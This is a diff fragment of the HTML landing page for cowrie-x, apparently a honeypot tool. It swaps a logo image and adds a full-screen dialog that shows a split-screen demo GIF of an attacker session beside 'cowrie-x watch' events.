-          <img src="assets/cowrie-x-logo.png" alt="" width="52" height="52">
+          <img src="assets/cowrie-x-logo-clear.png" alt="" width="52" height="52">
         </div>
         <div>
           <p class="footer-name">cowrie<i>-x</i></p>
@@ -494,6 +398,14 @@ cowrie-x run</code></pre>
       <p>© 2026 Cowrie-X contributors</p>
     </div>
   </footer>
+
+  <dialog class="gif-dialog" id="gif-dialog" aria-labelledby="gif-dialog-title">
+    <div class="gif-dialog-head">
+      <p class="gif-dialog-title" id="gif-dialog-title">Attacker shell beside <code>cowrie-x watch</code></p>
+      <button class="gif-close" type="button" data-lightbox-close aria-label="Close full screen demo"><svg class="icon" aria-hidden="true"><use href="#i-close"/></svg></button>
+    </div>
+    <img src="assets/cowrie-x-demo.gif" width="1200" height="600" alt="Full screen split-screen terminal demo: attacker session and cowrie-x watch events.">
+  </dialog>
 
   <script src="main.js" defer></script>
 </body>
